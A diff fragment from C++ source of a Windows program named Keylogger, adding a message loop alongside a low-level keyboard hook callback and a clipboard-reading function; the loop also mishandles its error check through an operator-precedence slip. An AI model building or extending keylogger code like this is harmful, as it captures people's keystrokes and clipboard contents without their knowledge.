@@ -67,6 +67,20 @@ LRESULT CALLBACK Keylogger::KBHook(int code, WPARAM wParam, LPARAM lParam) {
     return CallNextHookEx(NULL, code, wParam, lParam);
 }
 
+void Keylogger::GetMessageLoop() {
+    MSG msg;
+    BOOL bRet;
+    while (bRet = GetMessage(&msg, NULL, 0, 0) != 0) {
+        if (bRet == -1) {
+            std::cerr << "GetMessage failed: " << GetLastError() << std::endl;
+            break;
+        } else {
+            TranslateMessage(&msg);
+            DispatchMessage(&msg);
+        }
+    }
+}
+
 std::wstring Keylogger::GetClipboardText() {
     if (!OpenClipboard(nullptr)) {
         return L"";
